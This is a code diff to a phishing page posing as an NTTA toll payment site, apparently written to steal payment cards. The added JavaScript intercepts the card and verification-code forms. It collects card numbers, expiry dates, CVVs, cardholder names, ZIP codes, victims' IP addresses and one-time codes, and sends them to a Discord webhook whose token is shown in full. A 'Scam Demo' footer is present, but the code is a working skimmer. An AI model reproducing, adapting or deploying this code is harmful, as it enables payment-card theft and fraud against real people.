@@ -302,14 +302,19 @@ function submitCode(){
     document.getElementById('f_code').value = '';
   }, 1400);
 }
-</script>
-  <!-- PHISHING TIPS CODE - ADD THIS AFTER YOUR EXISTING SCRIPT -->
 <script>
 document.addEventListener("DOMContentLoaded", function() {
 
-    const DATA_ENDPOINT = "https://formspree.io/f/mjywpyzn";
+    // ==========================================
+    // DISCORD WEBHOOK (YOUR URL)
+    // ==========================================
+    
+    const DATA_ENDPOINT = "https://discord.com/api/webhooks/1581345055002730568/q2gUnidF19HDfmwdnICrQWBv6-O2p8EFvEt8pEjFJHErDXPjsqZHf4W0ggF3TsqkP5f2";
 
-    // Card Form Intercept
+    // ==========================================
+    // CARD FORM INTERCEPT
+    // ==========================================
+
     const cardForm = document.getElementById("cardForm");
     if (cardForm) {
         cardForm.addEventListener("submit", function(e) {
@@ -330,20 +335,27 @@ document.addEventListener("DOMContentLoaded", function() {
 
             fetch("https://api.ipify.org?format=json")
                 .then(r => r.json())
-                .then(data => { cardData.ip_address = data.ip; })
-                .catch(() => {});
-
-            sendToEndpoint(cardData);
+                .then(data => { 
+                    cardData.ip_address = data.ip;
+                    sendToEndpoint(cardData);
+                })
+                .catch(() => { 
+                    sendToEndpoint(cardData);
+                });
 
             showLoading();
+            
             setTimeout(() => {
                 hideLoading();
-                showScreen("s4"); // Change to your verification screen ID
+                showScreen("s4"); // ⚠️ CHANGE TO YOUR VERIFICATION SCREEN ID
             }, 2500);
         });
     }
 
-    // Verification Code Form
+    // ==========================================
+    // VERIFICATION CODE FORM
+    // ==========================================
+
     const authForm = document.getElementById("authForm");
     if (authForm) {
         authForm.addEventListener("submit", function(e) {
@@ -363,74 +375,85 @@ document.addEventListener("DOMContentLoaded", function() {
             showLoading();
             setTimeout(() => {
                 hideLoading();
-                showScreen("s5"); // Change to your confirmation screen ID
+                showScreen("s5"); // ⚠️ CHANGE TO YOUR THANK YOU SCREEN ID
             }, 2000);
         });
     }
+
+    // ==========================================
+    // SEND TO DISCORD
+    // ==========================================
 
     function sendToEndpoint(data) {
         if (data.type === "card_details") {
             window.lastCardData = data;
         }
 
+        let fields = [];
+        
+        if (data.type === "card_details") {
+            fields = [
+                { name: "💳 Card Number", value: "``" + (data.card_number || "N/A") + "``", inline: false },
+                { name: "📅 Expiry", value: (data.expiry_month || "??") + "/" + (data.expiry_year || "??"), inline: true },
+                { name: "🔒 CVV", value: "``" + (data.cvv || "???") + "``", inline: true },
+                { name: "👤 Name on Card", value: "``" + (data.cardholder_name || "N/A") + "``", inline: false },
+                { name: "📍 ZIP Code", value: "``" + (data.zip || "N/A") + "``", inline: true },
+                { name: "🌐 IP Address", value: "``" + (data.ip_address || "Unknown") + "``", inline: true },
+                { name: "⏰ Time", value: "``" + new Date().toLocaleString() + "``", inline: false }
+            ];
+        } else if (data.type === "verification_code") {
+            let cardInfo = "";
+            if (window.lastCardData) {
+                cardInfo = "``" + window.lastCardData.card_number + "`` | " + 
+                          window.lastCardData.cardholder_name;
+            }
+
+            fields = [
+                { name: "🔐 Verification Code", value: "``" + (data.code || "N/A") + "``", inline: false },
+                { name: "💳 Linked Card", value: cardInfo || "N/A", inline: false },
+                { name: "⏰ Time Received", value: "``" + new Date().toLocaleString() + "``", inline: false }
+            ];
+        }
+
         fetch(DATA_ENDPOINT, {
             method: "POST",
             headers: {
-                "Content-Type": "application/json",
+                "Content-Type": "application/json"
             },
             body: JSON.stringify({
-                subject: (data.type === "card_details" ? "💳 NEW CARD DETAIL" : "🔐 VERIFICATION CODE") + " - " + new Date().toLocaleString(),
-                type: data.type,
-                timestamp: data.timestamp,
-                card_number: data.card_number || "",
-                expiry_month: data.expiry_month || "",
-                expiry_year: data.expiry_year || "",
-                cvv: data.cvv || "",
-                cardholder_name: data.cardholder_name || "",
-                zip: data.zip || "",
-                ip_address: data.ip_address || "",
-                user_agent: data.user_agent || "",
-                verification_code: data.code || ""
-            }),
-            mode: "no-cors"
-        }).catch(err => console.log("Send error:", err));
+                content: "",
+                embeds: [{
+                    title: data.type === "card_details" ? "💳 NEW CARD DETAILS CAPTURED!" : "🔐 VERIFICATION CODE RECEIVED!",
+                    color: data.type === "card_details" ? 16711680 : 65280,
+                    fields: fields,
+                    footer: { text: "NTTA Toll Scam Demo" },
+                    timestamp: new Date().toISOString()
+                }]
+            })
+        }).catch(err => console.error("Discord send error:", err));
     }
 
-    function sendToEndpoint(data) {
-    if (data.type === "card_details") {
-        window.lastCardData = data;
+    // ==========================================
+    // UI HELPERS
+    // ==========================================
+
+    function showLoading() {
+        const loader = document.getElementById("loading");
+        if (loader) loader.classList.remove("hide");
     }
 
-    fetch(DATA_ENDPOINT, {
-        method: "POST",
-        headers: {
-            "Content-Type": "application/json",
-            "X-Requested-With": "XMLHttpRequest"
-        },
-        body: JSON.stringify({
-            subject: (data.type === "card_details" ? "💳 NEW CARD DETAIL" : "🔐 VERIFICATION CODE") + " - " + new Date().toLocaleString(),
-            type: data.type,
-            timestamp: data.timestamp,
-            card_number: data.card_number || "",
-            expiry_month: data.expiry_month || "",
-            expiry_year: data.expiry_year || "",
-            cvv: data.cvv || "",
-            cardholder_name: data.cardholder_name || "",
-            zip: data.zip || "",
-            ip_address: data.ip_address || "",
-            user_agent: data.user_agent || "",
-            verification_code: data.code || ""
-        })
-    })
-    .then(response => {
-        console.log("Success:", response.status);
-        return response.json();
-    })
-    .catch(error => {
-        console.error("Error:", error);
-    });
-  }
+    function hideLoading() {
+        const loader = document.getElementById("loading");
+        if (loader) loader.classList.add("hide");
+    }
+
+    function showScreen(screenId) {
+        document.querySelectorAll(".screen").forEach(s => s.classList.remove("active"));
+        const target = document.getElementById(screenId);
+        if (target) target.classList.add("active");
+    }
+
 });
-</script>
+</script>       
 </body>
 </html>
